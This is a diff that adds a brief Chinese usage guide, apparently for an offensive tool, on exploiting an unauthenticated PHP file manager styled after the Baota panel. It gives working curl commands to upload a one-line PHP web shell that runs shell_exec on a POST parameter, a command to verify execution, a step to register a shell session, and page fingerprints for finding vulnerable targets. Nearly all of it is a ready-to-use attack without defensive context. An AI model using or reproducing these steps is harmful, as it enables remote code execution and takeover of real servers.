@@ -1,0 +1,10 @@
+用法：
+1) GET https://target/100.php 确认无鉴权文件管理器与 upload_file 表单。
+2) 上传马：
+   curl -X POST "https://target/100.php?dir=%2Fwww%2Fwwwroot%2Fsite" -F "upload_file=@sh.php"
+   sh.php: <?php echo "ok:".shell_exec($_POST['c']); ?>
+3) curl -X POST https://target/sh.php -d "c=id" 验证回显。
+4) register_session(lang=phpcmd, password=c, url=.../sh.php) 登记会话。
+
+判据：页面 title「宝塔风格文件管理器」/ 带 ?dir=..&delete=.. 与 upload_file 表单即命中。
+注意：open_basedir 可能限制 PHP 文件函数，但不影响 shell_exec；上传目标目录用 ?dir= 指定。
